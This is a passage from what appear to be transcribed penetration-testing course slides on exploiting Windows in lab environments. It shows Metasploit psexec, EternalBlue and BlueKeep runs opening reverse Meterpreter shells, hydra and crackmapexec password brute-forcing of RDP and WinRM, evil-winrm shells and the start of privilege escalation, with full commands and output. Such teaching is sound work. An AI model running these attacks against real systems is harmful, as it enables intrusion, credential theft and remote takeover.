+   6   encoder/x86/service                                                manual     No     Register Service
+   7   exploit/windows/local/current_user_psexec         1999-01-01       excellent  No     PsExec via Current User Token
+   8   exploit/windows/local/wmi                          1999-01-01       excellent  No     Windows Management Instrumentation (WMI) Remote Command Execution
+   9   exploit/windows/smb/ms17_010_psexec               2017-03-14       normal     Yes    MS17-010 EternalRomance/EternalSynergy/EternalChampion SMB Remote Windows Code Execution
+   10  exploit/windows/smb/psexec                       1999-01-01       manual     No     Microsoft Windows Authenticated User Code Execution
+   11  exploit/windows/smb/psexec_psh                   1999-01-01       manual     No     Microsoft Windows Authenticated Powershell Command Execution
+   12  exploit/windows/smb/webexec                       2018-10-24       manual     No     WebExec Authenticated User Code Execution
+
+
+PAGE 18
+======
+
+[1] (terminal — msf psexec module run against the SMB target; the frame starts in
+    the middle of the options table)
+
+msf5 exploit(windows/smb/psexec) > show options
+
+   Name      Current Setting  Required  Description
+   ----      ---------------  --------  -----------
+   EXITFUNC  thread           yes       Exit technique (Accepted: '', seh, thread, process, none)
+   LHOST     10.10.5.2        yes       The listen address (an interface may be specified)
+   LPORT     4444             yes       The listen port
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   Automatic
+
+msf5 exploit(windows/smb/psexec) > set RHOSTS 10.2.24.221
+RHOSTS => 10.2.24.221
+msf5 exploit(windows/smb/psexec) > set SMBUser Administrator
+SMBUser => Administrator
+msf5 exploit(windows/smb/psexec) > set SMBPass qwertyuiop
+SMBPass => qwertyuiop
+msf5 exploit(windows/smb/psexec) > exploit
+
+[*] Started reverse TCP handler on 10.10.5.2:4444
+[*] 10.2.24.221:445 - Connecting to the server...
+[*] 10.2.24.221:445 - Authenticating to 10.2.24.221:445 as user 'Administrator'...
+[*] 10.2.24.221:445 - Selecting PowerShell target
+[*] 10.2.24.221:445 - Executing the payload...
+[+] 10.2.24.221:445 - Service start timed out, OK if running a command or non-service executable...
+[*] Sending stage (176195 bytes) to 10.2.24.221
+[*] Meterpreter session 1 opened (10.10.5.2:4444 -> 10.2.24.221:49705) at 2021-12-25 02:20:04 +0530
+
+meterpreter >
+
+[2] MS17-010 ETERNALBLUE EXPLOIT
+
+  • EternalBlue (MS17-010/CVE-2017-0144) is the name given to a collection of
+    Windows vulnerabilities and exploits that allow attackers to remotely execute
+    arbitrary code and gain access to a Windows system and consequently the
+    network that the target system is a part of.
+
+  • The EternalBlue exploit was developed by the NSA (National Security Agency)
+    to take advantage of the MS17-010 vulnerability and was leaked to the public
+    by a hacker group called the Shadow Brokers in 2017.
+
+  • The EternalBlue exploit takes advantage of a vulnerability in the Windows
+    SMBv1 protocol that allows attackers to send specially crafted packets that
+    consequently facilitate the execution of arbitrary commands.
+
+
+PAGE 19
+======
+
+[1] MS17-010 ETERNALBLUE EXPLOIT
+
+  • The EternalBlue exploit was used in the WannaCry ransomware attack on June
+    27, 2017 to exploit other Windows systems across networks with the objective
+    of spreading the ransomware to as many systems as possible.
+
+  • This vulnerability affects multiple versions of Windows:
+
+      - Windows Vista
+      - Windows 7
+      - Windows Server 2008
+      - Windows 8.1
+      - Windows Server 2012
+      - Windows 10
+      - Windows Server 2016
+
+[2] MS17-010 ETERNALBLUE EXPLOIT
+
+  • Microsoft released a patch for the vulnerability in March, 2017, however,
+    many users and companies have still not yet patched their systems.
+
+  • The EternalBlue exploit has a MSF auxiliary module that can be used to check
+    if a target system if vulnerable to the exploit and also has an exploit
+    module that can be used to exploit the vulnerability on unpatched systems.
+
+  • The EternalBlue exploit module can be used to exploit vulnerable Windows
+    systems and consequently provide us with a privileged meterpreter session on
+    the target system.
+
+  • In addition to MSF modules, we can also manually exploit the vulnerability by
+    utilizing publicly available exploit code.
+
+
+PAGE 20
+======
+
+[1] TOOLS & ENVIRONMENT
+
+  • AutoBlue-MS17-010: https://github.com/3ndG4me/AutoBlue-MS17-010
+
+  • Target system: Windows Server 2008 R2
+
+  • Penetration Testing distribution: Kali Linux
+
+[2] (terminal — nmap scan of the target before running the manual exploit)
+
+kali@kali:~/Desktop/EternalBlue/AutoBlue-MS17-010
+> $ sudo nmap -sV -p 445 -O 10.10.10.12
+[sudo] password for kali:
+Starting Nmap 7.92 ( https://nmap.org ) at 2021-12-24 19:05 EST
+Nmap scan report for 10.10.10.12
+Host is up (0.00037s latency).
+
+PORT    STATE SERVICE      VERSION
+445/tcp open  microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+MAC Address: 08:00:27:CE:9D:1A (Oracle VirtualBox virtual NIC)
+
+Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port
+Device type: general purpose
+Running: Microsoft Windows 7|2008|8.1
+OS CPE: cpe:/o:microsoft:windows_7::- cpe:/o:microsoft:windows_7::sp1 cpe:/o:microsoft:windows_server_2008::sp1 cpe:/o:microsoft:windows_server_2008:r2 cpe:/o:microsoft:windows_8 cpe:/o:microsoft:windows_8.1
+OS details: Microsoft Windows 7 SP0 - SP1, Windows Server 2008 SP1, Windows Server 2008 R2, Windows 8, or Windows 8.1 Update 1
+Network Distance: 1 hop
+Service Info: OS: Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 8.24 seconds
+
+kali@kali:~/Desktop/EternalBlue/AutoBlue-MS17-010
+>
+
+
+PAGE 21
+======
+
+[1] (terminal — nmap vulnerability script against MS17-010; the frame starts at
+    the "Starting Nmap" line, the command itself is not visible)
+
+Starting Nmap 7.92 ( https://nmap.org ) at 2021-12-24 19:06 EST
+Nmap scan report for 10.10.10.12
+Host is up (0.00031s latency).
+
+PORT    STATE SERVICE      VERSION
+445/tcp open  microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+MAC Address: 08:00:27:CE:9D:1A (Oracle VirtualBox virtual NIC)
+
+Service Info: OS: Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb-vuln-ms17-010:
+|   VULNERABLE:
+|   Remote Code Execution vulnerability in Microsoft SMBv1 servers (ms17-010)
+|     State: VULNERABLE
+|     IDs:  CVE:CVE-2017-0143
+|     Risk factor: HIGH
+|       A critical remote code execution vulnerability exists in Microsoft SMBv1
+|       servers (ms17-010).
+|
+|     Disclosure date: 2017-03-14
+|     References:
+|       https://technet.microsoft.com/en-us/library/security/ms17-010.aspx
+|       https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2017-0143
+|_      https://blogs.technet.microsoft.com/msrc/2017/05/12/customer-guidance-for-wannacrypt-attacks/
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 6.83 seconds
+
+kali@kali:~/Desktop/EternalBlue/AutoBlue-MS17-010
+
+[2] (terminal — msf ms17_010_eternalblue exploit run against 10.10.10.12)
+
+msf6 exploit(windows/smb/ms17_010_eternalblue) > set RHOSTS 10.10.10.12
+RHOSTS => 10.10.10.12
+msf6 exploit(windows/smb/ms17_010_eternalblue) > exploit
+
+[*] Started reverse TCP handler on 10.10.10.10:4444
+[*] 10.10.10.12:445 - Using auxiliary/scanner/smb/smb_ms17_010 as check
+[+] 10.10.10.12:445 - Host is likely VULNERABLE to MS17-010! - Windows Server 2008 R2 Standard 7601 Service Pack 1 x64 (64-bit)
+[*] 10.10.10.12:445 - Scanned 1 of 1 hosts (100% complete)
+[+] 10.10.10.12:445 - The target is vulnerable.
+[*] 10.10.10.12:445 - Connecting to target for exploitation.
+[+] 10.10.10.12:445 - Connection established for exploitation.
+[+] 10.10.10.12:445 - Target OS selected valid for OS indicated by SMB reply
+[*] 10.10.10.12:445 - CORE raw buffer dump (51 bytes)
+[*] 10.10.10.12:445 - 0x00000000  57 69 6e 64 6f 77 73 20 53 65 72 76 65 72 20 32  Windows Server 2
+[*] 10.10.10.12:445 - 0x00000010  30 30 38 20 52 32 20 53 74 61 6e 64 61 72 64 20 008 R2 Standard
+[*] 10.10.10.12:445 - 0x00000020  37 36 30 31 20 53 65 72 76 69 63 65 20 50 61 63 7601 Service Pac
+[*] 10.10.10.12:445 - 0x00000030  6b 20 31                                         k 1
+[+] 10.10.10.12:445 - Target arch selected valid for arch indicated by DCE/RPC reply
+[*] 10.10.10.12:445 - Trying exploit with 12 Groom Allocations.
+[*] 10.10.10.12:445 - Sending all but last fragment of exploit packet
+[*] 10.10.10.12:445 - Starting non-paged pool grooming
+[+] 10.10.10.12:445 - Sending SMBv2 buffers
+[+] 10.10.10.12:445 - Closing SMBv1 connection creating free hole adjacent to SMBv2 buffer.
+[*] 10.10.10.12:445 - Sending final SMBv2 buffers.
+[screenshot ends here — the exploit continues below the frame]
+
+
+PAGE 22
+======
+
+[1] EXPLOITING RDP
+
+  • The Remote Desktop Protocol (RDP) is a proprietary GUI remote access protocol
+    developed by Microsoft and is used to remotely connect and interact with a
+    Windows system.
+
+  • RDP uses TCP port 3389 by default, and can also be configured to run on any
+    other TCP port.
+
+  • RDP authentication requires a legitimate user account on the target system as
+    well as the user's password in clear-text.
+
+  • We can perform an RDP brute-force attack to identify legitimate user
+    credentials that we can use to gain remote access to the target system.
+
+[2] (terminal — service scan of the RDP target)
+
+root@attackdefense:~# nmap -sV 10.2.24.86
+Starting Nmap 7.70 ( https://nmap.org ) at 2021-12-26 04:40 IST
+Stats: 0:00:32 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
+Service scan Timing: About 33.33% done; ETC: 04:42 (0:01:04 remaining)
+Stats: 0:01:44 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
+Service scan Timing: About 88.89% done; ETC: 04:42 (0:00:13 remaining)
+
+Nmap scan report for 10.2.24.86
+Host is up (0.0029s latency).
+Not shown: 991 closed ports
+PORT      STATE SERVICE       VERSION
+135/tcp   open  msrpc         Microsoft Windows RPC
+139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+445/tcp   open  microsoft-ds  Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+3333/tcp  open  ssl/dec-notes?
+49152/tcp open  msrpc         Microsoft Windows RPC
+49153/tcp open  msrpc         Microsoft Windows RPC
+49154/tcp open  msrpc         Microsoft Windows RPC
+49155/tcp open  msrpc         Microsoft Windows RPC
+49163/tcp open  msrpc         Microsoft Windows RPC
+Service Info: OSs: Windows, Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 109.50 seconds
+root@attackdefense:~#
+
+
+PAGE 23
+======
+
+[1] (terminal — RDP scanner module selected)
+
+msf5 > search rdp_scanner
+
+Matching Modules
+================
+
+   #  Name                             Disclosure Date  Rank    Check  Description
+   -  ----                             ---------------  ----    -----  -----------
+   0  auxiliary/scanner/rdp/rdp_scanner normal   No     Identify endpoints speaking the Remote Desktop Protocol (RDP)
+
+msf5 > use auxiliary/scanner/rdp/rdp_scanner
+[screenshot ends here]
+
+[2] (terminal — rdp_scanner options, then run against the non-standard port 3333)
+
+msf5 auxiliary(scanner/rdp/rdp_scanner) > show options
+
+   Name             Current Setting  Required  Description
+   ----             ---------------  --------  -----------
+   DETECT_NLA       true             yes       Detect Network Level Authentication (NLA)
+   RDP_CLIENT_IP    192.168.0.100    yes       The client IPv4 address to report during connect
+   RDP_CLIENT_NAME  rdesktop         no        The client computer name to report during connect, UNSET = random
+   RDP_DOMAIN                        no        The client domain name to report during connect
+   RDP_USER                          no        The username to report during connect, UNSET = random
+   RHOSTS                            yes       The target host(s), range CIDR identifier, or hosts file with syntax 'file:<path>'
+   RPORT            3389             yes       The target port (TCP)
+   THREADS          1                yes       The number of concurrent threads (max one per host)
+
+msf5 auxiliary(scanner/rdp/rdp_scanner) > set RHOSTS 10.2.24.86
+RHOSTS => 10.2.24.86
+msf5 auxiliary(scanner/rdp/rdp_scanner) > set RPORT 3333
+RPORT => 3333
+msf5 auxiliary(scanner/rdp/rdp_scanner) > run
+
+[*] 10.2.24.86:3333 - Detected RDP on 10.2.24.86:3333 (Windows version: 6.3.9600) (Requires NLA: Yes)
+[*] 10.2.24.86:3333 - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+
+[3] (terminal — RDP brute-force with hydra)
+
+root@attackdefense:~# hydra -L /usr/share/metasploit-framework/data/wordlists/common_users.txt -P /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt rdp://10.2.24.86 -s 3333
+Hydra v9.0 (c) 2019 by van Hauser/THC - Please do not use in military or secret service organizations, or for illegal purposes.
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2021-12-26 04:48:34
+[WARNING] rdp servers often don't like many connections, use -t 1 or -t 4 to reduce the number of parallel connections and -W 1 or -W 3 to wait between connection to allow the server to recover
+[INFO] Reduced number of tasks to 4 (rdp does not like many parallel connections)
+[WARNING] the rdp module is experimental. Please test, report - and if possible, fix.
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 7063 login tries (1:7/p:1009), ~1766 tries per task
+[DATA] attacking rdp://10.2.24.86:3333/
+[3333][rdp] host: 10.2.24.86   login: sysadmin   password: samantha
+[ERROR] freerdp: The connection failed to establish.
+
+[4] (terminal — xfreerdp login with the recovered credentials; certificate-name
+    mismatch warnings)
+
+root@attackdefense:~# xfreerdp /u:administrator /p:qwertyuiop /v:10.2.24.86:3333
+[04:51:09:961] [177782:177783] [INFO][com.freerdp.client.common.cmdline] - loading channelEx cliprdr
+[04:51:09:986] [177782:177783] [ERROR][com.freerdp.crypto] - @@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@
+[04:51:09:986] [177782:177783] [ERROR][com.freerdp.crypto] - @   WARNING: CERTIFICATE NAME MISMATCH!   @
+[04:51:09:986] [177782:177783] [ERROR][com.freerdp.crypto] - @@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@
+[04:51:09:986] [177782:177783] [ERROR][com.freerdp.crypto] - The hostname used for this connection (10.2.24.86:3333)
+[04:51:09:986] [177782:177783] [ERROR][com.freerdp.crypto] - does not match the name given in the certificate:
+[04:51:09:986] [177782:177783] [ERROR][com.freerdp.crypto] - Common Name (CN):
+[04:51:09:986] [177782:177783] [ERROR][com.freerdp.crypto] -     WIN-OMCNBKR66MN
+[04:51:09:986] [177782:177783] [ERROR][com.freerdp.crypto] - A valid certificate for the wrong name should NOT be trusted!
+Certificate details for 10.2.24.86:3333 (RDP-Server):
+      Common Name: WIN-OMCNBKR66MN
+      Subject:     CN = WIN-OMCNBKR66MN
+      Issuer:      CN = WIN-OMCNBKR66MN
+      Thumbprint:  01:60:33:94:06:7a:2d:e6:19:cc:8f:e8:18:f7:be:00:ad:61:13:30
+The above X.509 certificate could not be verified, possibly because you do not have the CA certificate in your certificate store, or the certificate has expired.
+
+
+PAGE 24
+======
+
+[1] CVE-2019-0708 - BLUEKEEP
+
+  • BlueKeep (CVE-2019-0708) is the name given to an RDP vulnerability in Windows
+    that could potentially allow attackers to remotely execute arbitrary code and
+    gain access to a Windows system and consequently the network that the target
+    system is a part of.
+
+  • The BlueKeep vulnerability was made public by Microsoft in May 2019.
+
+  • The BlueKeep exploit takes advantage of a vulnerability in the Windows RDP
+    protocol that allows attackers to gain access to a chunk of kernel memory
+    consequently allowing them to remotely execute arbitrary code at the system
+    level without authentication.
+
+[2] CVE-2019-0708 - BLUEKEEP
+
+  • Microsoft released a patch for this vulnerability on May 14th, 2019 and has
+    urged companies to patch this vulnerability as soon as possible.
+
+  • At the time of discovery, about 1 million systems worldwide were found to be
+    vulnerable.
+
+  • The BlueKeep vulnerability affects multiple versions of Windows:
+
+      - XP
+      - Vista
+      - Windows 7
+      - Windows Server 2008 & R2
+
+
+PAGE 25
+======
+
+[1] CVE-2019-0708 - BLUEKEEP EXPLOIT
+
+  • The BlueKeep vulnerability has various illegitimate PoC's and exploit code
+    that could be malicious in nature. It is therefore recommended to only
+    utilize verified exploit code and modules for exploitation.
+
+  • The BlueKeep exploit has an MSF auxiliary module that can be used to check if
+    a target system if vulnerable to the exploit and also has an exploit module
+    that can be used to exploit the vulnerability on unpatched systems.
+
+  • The BlueKeep exploit module can be used to exploit vulnerable Windows systems
+    and consequently provide us with a privileged meterpreter session on the
+    target system.
+
+Note: Targeting Kernel space memory and applications can cause system crashes.
+
+[2] (terminal — searching msf for the BlueKeep modules)
+
+msf6 > search BlueKeep
+
+Matching Modules
+================
+
+   #  Name                                          Disclosure Date  Rank    Check  Description
+   -  ----                                          ---------------  ----    -----  -----------
+   0  auxiliary/scanner/rdp/cve_2019_0708_bluekeep  2019-05-14       normal  Yes    CVE-2019-0708 BlueKeep Microsoft Remote Desktop RCE Check
+   1  exploit/windows/rdp/cve_2019_0708_bluekeep_rce 2019-05-14      manual  Yes    CVE-2019-0708 BlueKeep RDP Remote Windows Kernel Use After Free
+
+Interact with a module by name or index. For example info 1, use 1 or use exploit/windows/rdp/cve_2019_0708_bluekeep_rce
+
+msf6 > use 0
+msf6 auxiliary(scanner/rdp/cve_2019_0708_bluekeep) >
+
+
+PAGE 26
+======
+
+[1] (terminal — BlueKeep exploit with automatic target; aborted with bad-config)
+
+        Name      Current Setting  Required  Description
+        ----      ---------------  --------  -----------
+        EXITFUNC  thread           yes       Exit technique (Accepted: '', seh, thread, process, none)
+        LHOST     10.10.10.10      yes       The listen address (an interface may be specified)
+        LPORT     4444             yes       The listen port
+
+Exploit target:
+
+        Id  Name
+        --  ----
+        0   Automatic targeting via fingerprinting
+
+msf6 exploit(windows/rdp/cve_2019_0708_bluekeep_rce) > set RHOSTS 10.10.10.7
+RHOSTS => 10.10.10.7
+msf6 exploit(windows/rdp/cve_2019_0708_bluekeep_rce) > exploit
+
+[*] Started reverse TCP handler on 10.10.10.10:4444
+[*] 10.10.10.7:3389 - Running automatic check ("set AutoCheck false" to disable)
+[*] 10.10.10.7:3389 - Using auxiliary/scanner/rdp/cve_2019_0708_bluekeep as check
+[+] 10.10.10.7:3389    - The target is vulnerable. The target attempted cleanup of the incorrectly-bound MS_T120 channel.
+[*] 10.10.10.7:3389    - Scanned 1 of 1 hosts (100% complete)
+[+] 10.10.10.7:3389    - The target is vulnerable. The target attempted cleanup of the incorrectly-bound MS_T120 channel.
+[*] 10.10.10.7:3389    - Exploit aborted due to failure: bad-config: Set the most appropriate target manually. If you are targeting 2008, make sure fDisableCam=0 !
+[*] Exploit completed, but no session was created.
+msf6 exploit(windows/rdp/cve_2019_0708_bluekeep_rce) >
+
+[2] (same terminal — exploit targets listed, target 2 selected, exploit re-run)
+
+Exploit targets:
+
+   Id  Name
+   --  ----
+   0   Automatic targeting via fingerprinting
+   1   Windows 7 SP1 / 2008 R2 (6.1.7601 x64)
+   2   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - Virtualbox 6)
+   3   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - VMWare 14)
+   4   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - VMWare 15)
+   5   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - VMWare 15.1)
+   6   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - Hyper-V)
+   7   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - AWS)
+   8   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - QEMU/KVM)
+
+msf6 exploit(windows/rdp/cve_2019_0708_bluekeep_rce) > set target 2
+target => 2
+msf6 exploit(windows/rdp/cve_2019_0708_bluekeep_rce) > exploit
+
+[*] Started reverse TCP handler on 10.10.10.10:4444
+[*] 10.10.10.7:3389 - Running automatic check ("set AutoCheck false" to disable)
+[*] 10.10.10.7:3389 - Using auxiliary/scanner/rdp/cve_2019_0708_bluekeep as check
+[+] 10.10.10.7:3389    - The target is vulnerable. The target attempted cleanup of the incorrectly-bound MS_T120 channel.
+[*] 10.10.10.7:3389    - Scanned 1 of 1 hosts (100% complete)
+[+] 10.10.10.7:3389    - The target is vulnerable. The target attempted cleanup of the incorrectly-bound MS_T120 channel.
+[*] 10.10.10.7:3389 - Using CHUNK grooming strategy. Size 250MB, target address 0xfffffa8011e07000, Channel count 1.
+[+] 10.10.10.7:3389 - | Entering Danger Zone |
+[*] 10.10.10.7:3389 - Surfing channels ...
+[*] 10.10.10.7:3389 - Lobbing eggs ...
+[screenshot ends here — the exploit continues below the frame]
+
+
+PAGE 27
+======
+
+[1] EXPLOITING WINRM
+
+  • Windows Remote Management (WinRM) is a Windows remote management protocol
+    that can be used to facilitate remote access with Windows systems over
+    HTTP(S).
+
+  • Microsoft implemented WinRM in to Windows in order to make life easier for
+    system administrators.
+
+  • WinRM is typically used in the following ways:
+
+      - Remotely access and interact with Windows hosts on a local network.
+      - Remotely access and execute commands on Windows systems.
+      - Manage and configure Windows systems remotely.
+
+  • WinRM typically uses TCP port 5985 and 5986 (HTTPS).
+
+[2] EXPLOITING WINRM
+
+  • WinRM implements access control and security for communication between
+    systems through various forms of authentication.
+
+  • We can utilize a utility called "crackmapexec" to perform a brute-force on
+    WinRM in order to identify users and their passwords as well as execute
+    commands on the target system.
+
+  • We can also utilize a ruby script called "evil-winrm" to obtain a command
+    shell session on the target system.
+
+[3] (terminal — service scan showing WinRM on 5985; the frame starts at the
+    "Starting Nmap" line, the command itself is not visible)
+
+Starting Nmap 7.70 ( https://nmap.org ) at 2021-12-26 06:39 IST
+Nmap scan report for 10.2.18.45
+Host is up (0.0032s latency).
+
+PORT     STATE SERVICE VERSION
+5985/tcp open  http    Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 6.57 seconds
+root@attackdefense:~#
+
+
+PAGE 28
+======
+
+[1] (terminal — WinRM password brute-force with crackmapexec; the frame is a
+    single command line, the result is below it)
+
+root@attackdefense:~# crackmapexec winrm 10.2.18.45 -u administrator -p /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
+
+[2] (terminal — valid credentials found, then commands executed over WinRM)
+
+root@attackdefense:~# crackmapexec winrm 10.2.18.45 -u administrator -p tinkerbell -x "whoami"
+10.2.18.45  5985  NONE  http://10.2.18.45:5985/wsman
+10.2.18.45  5985  NONE  [+] None\administrator:tinkerbell (Pwn3d!)
+10.2.18.45  5985  NONE  [+] Executed command
+10.2.18.45  5985  NONE  server\administrator
+
+root@attackdefense:~# crackmapexec winrm 10.2.18.45 -u administrator -p tinkerbell -x "systeminfo"
+10.2.18.45  5985  NONE  http://10.2.18.45:5985/wsman
+10.2.18.45  5985  NONE  [+] None\administrator:tinkerbell (Pwn3d!)
+10.2.18.45  5985  NONE  [+] Executed command
+10.2.18.45  5985  NONE
+Host Name:                                 SERVER
+OS Name:                                   Microsoft Windows Server 2019 Datacenter
+OS Version:                                10.0.17763 N/A Build 17763
+OS Manufacturer:                           Microsoft Corporation
+OS Configuration:                          Standalone Server
+OS Build Type:                             Multiprocessor Free
+Registered Owner:                          EC2
+Registered Organization:                   Amazon.com
+Product ID:                                00430-00000-00000-AA975
+Original Install Date:                     10/1/2020, 2:03:19 PM
+System Boot Time:                          12/26/2021, 12:50:55 AM
+System Manufacturer:                       Xen
+System Model:                              HVM domU
+System Type:                               x64-based PC
+Processor(s):                              1 Processor(s) Installed.
+                                           [01]: Intel64 Family 6 Model 79 Stepping 1 GenuineIntel ~2300 Mhz
+BIOS Version:                              Xen 4.2.amazon, 8/24/2006
+Windows Directory:                         C:\Windows
+System Directory:                          C:\Windows\system32
+[screenshot ends here — the rest of systeminfo is below the frame]
+
+[3] (terminal — evil-winrm interactive shell with the same credentials)
+
+root@attackdefense:~# evil-winrm.rb -u administrator -p 'tinkerbell' -i 10.2.18.45
+
+PS C:\Users\Administrator\Documents> whoami
+server\administrator
+
+PS C:\Users\Administrator\Documents> ipconfig
+
+Windows IP Configuration
+
+Ethernet adapter Ethernet:
+
+   Connection-specific DNS Suffix  . : eu-central-1.compute.internal
+   Link-local IPv6 Address . . . . . : fe80::98c3:aacc:5009:1c9b%4
+   IPv4 Address. . . . . . . . . . . : 10.2.18.45
+   Subnet Mask . . . . . . . . . . . : 255.255.240.0
+   Default Gateway . . . . . . . . . : 10.2.16.1
+
+PS C:\Users\Administrator\Documents>
+
+
+PAGE 29
+======
+
+[1] STEP 3: We have discovered that winrm server is running on port 5985. By
+    default WinRM service uses port 5985 for HTTP. We will run the metasploit
+    winrm_login module to find the valid users and their passwords.
+
+Commands:
+
+msfconsole -q
+use auxiliary/scanner/winrm/winrm_login
+set RHOSTS demo.ine.local
+set USER_FILE /usr/share/metasploit-framework/data/wordlists/common_users.txt
+set PASS_FILE /usr/share/metasploit-framework/data/wordlists/unix_passwords.txt
+set VERBOSE false
+set PASSWORD anything
+exploit
+
+Note: This will take around 2-3 minutes.
+
+Note: We are setting the PASSWORD because in the recent version of the
+"winrm_login" module, the PASSWORD option is required unless using Kerberos
+authentication. Metasploit will still use the USERPASS_FILE file.
+
+[2] PRIVILEGE ESCALATION
+
+  • Privilege escalation is the process of exploiting vulnerabilities or
+    misconfigurations in systems to elevate privileges from one user to another,
+    typically to a user with administrative or root access on a system.
+
+  • Privilege escalation is a vital element of the attack life cycle and is a
+    major determinant in the overall success of a penetration test.
+
+  • After gaining an initial foothold on a target system you will be required to
+    elevate your privileges in order to perform tasks and functionality that
+    require administrative privileges.
+
+  • The importance of privilege escalation in the penetration testing process
+    cannot be overstated or overlooked. Developing your privilege escalation
+    skills will mark you out as a good penetration tester.
+
+
+PAGE 30
+======
+
+[1] WINDOWS KERNEL
+
+  • A Kernel is a computer program that is the core of an operating system and
+    has complete control over every resource and hardware on a system. It acts as
+    a translation layer between hardware and software and facilitates the
+    communication between these two layers.
+
+  • Windows NT is the kernel that comes pre-packaged with all versions of
+    Microsoft Windows and operates as a traditional kernel with a few exceptions
+    based on user design philosophy. It consists of two main modes of operation
+    that determine access to system resources and hardware:
+
+      - User Mode - Programs and services running in user mode have limited
+        access to system resources and functionality.
+      - Kernel Mode - Kernel mode has unrestricted access to system resources and
+        functionality with the added functionality of managing devices and system
+        memory.
+
+[2] WINDOWS KERNEL EXPLOITATION
+
+  • Kernel exploits on Windows will typically target vulnerabilities in the
+    Windows kernel to execute arbitrary code in order to run privileged system
+    commands or to obtain a system shell.
+
+  • This process will differ based on the version of Windows being targeted and
+    the kernel exploit being used.
+
+  • Privilege escalation on Windows systems will typically follow the following
+    methodology:
+
+      - Identifying kernel vulnerabilities
+      - Downloading, compiling and transferring kernel exploits onto the target
+        system.
+
+
+PAGE 31
+======
+
+[1] TOOLS & ENVIRONMENT
+
+  • Windows-Exploit-Suggester - This tool compares a targets patch levels against
+    the Microsoft vulnerability database in order to detect potential missing
+    patches on the target. It also notifies the user if there are public exploits
+    and Metasploit modules available for the missing bulletins.
+
+      - GitHub: https://github.com/AonCyberLabs/Windows-Exploit-Suggester
+
+  • Windows-Kernel-Exploits - Collection of Windows Kernel exploits sorted by
+    CVE.
+
+      - GitHub: https://github.com/SecWiki/windows-kernel-exploits/tree/master/MS16-135
+
+Note: The techniques demonstrated in this video are performed on a Windows 7 SP1
+VM.
+
+[2] (terminal — existing sessions, then the meterpreter session used for privesc)
+
+msf6 > sessions
+
+Active sessions
+===============
+
+   Id  Name         Type                 Information              Connection
+   --  ----         ----                 -----------              ----------
+   2   powershell   windows              Accountant @ WIN7-PC     10.10.10.10:4444 -> 10.10.10.7:49166 (10.10.10.7)
+   3   meterpreter  x64/windows          Win7-PC\Accountant @ WIN7-PC  10.10.10.10:4433 -> 10.10.10.7:49167 (10.10.10.7)
+
+msf6 > sessions 3
+[*] Starting interaction with 3...
+
+meterpreter > getuid
+Server username: Win7-PC\Accountant
+meterpreter > getprivs
+
+Enabled Process Privileges
+==========================
+
+Name
+----
+SeChangeNotifyPrivilege
+SeIncreaseWorkingSetPrivilege
+SeShutdownPrivilege
+SeTimeZonePrivilege
+SeUndockPrivilege
+[screenshot ends here]
+
+
+PAGE 32
+======
+
+[1] (terminal — getsystem fails; every technique is listed, the list is printed
+    twice as shown in the frame)
+
+meterpreter > getsystem
+[-] priv_elevate_getsystem: Operation failed: This function is not supported on this system. The following was attempted:
+[-] Named Pipe Impersonation (In Memory/Admin)
+[-] Named Pipe Impersonation (Dropper/Admin)
+[-] Token Duplication (In Memory/Admin)
+[-] Named Pipe Impersonation (RPCSS variant)
+[-] priv_elevate_getsystem: Operation failed: This function is not supported on this system. The following was attempted:
+[-] Named Pipe Impersonation (In Memory/Admin)
+[-] Named Pipe Impersonation (Dropper/Admin)
+[-] Token Duplication (In Memory/Admin)
+[-] Named Pipe Impersonation (RPCSS variant)
+meterpreter >
+
+[2] (terminal — session backgrounded, local_exploit_suggester selected)
+
+meterpreter >
+Background session 3? [y/N]
+
+msf6 > search suggester
+
+Matching Modules
+================
+
+   #  Name                                      Disclosure Date  Rank    Check  Description
+   -  ----                                      ---------------  ----    -----  -----------
+   0  post/multi/recon/local_exploit_suggester  normal   No     Multi Recon Local Exploit Suggester
+
+Interact with a module by name or index. For example info 0, use 0 or use post/multi/recon/local_exploit_suggester
+
+msf6 post(multi/recon/local_exploit_suggester) > show options
+
+Module options (post/multi/recon/local_exploit_suggester):
+
+   Name             Current Setting  Required  Description
+   ----             ---------------  --------  -----------
+   SESSION          3                yes       The session to run this module on
+   SHOWDESCRIPTION  false            yes       Displays a detailed description for the available exploits
+
+msf6 post(multi/recon/local_exploit_suggester) >
+
+
+PAGE 33
+======
+
+[1] (terminal — session list, then the local exploit suggester run against session 3)
+
+msf6 post(multi/recon/local_exploit_suggester) > sessions
+
+Active sessions
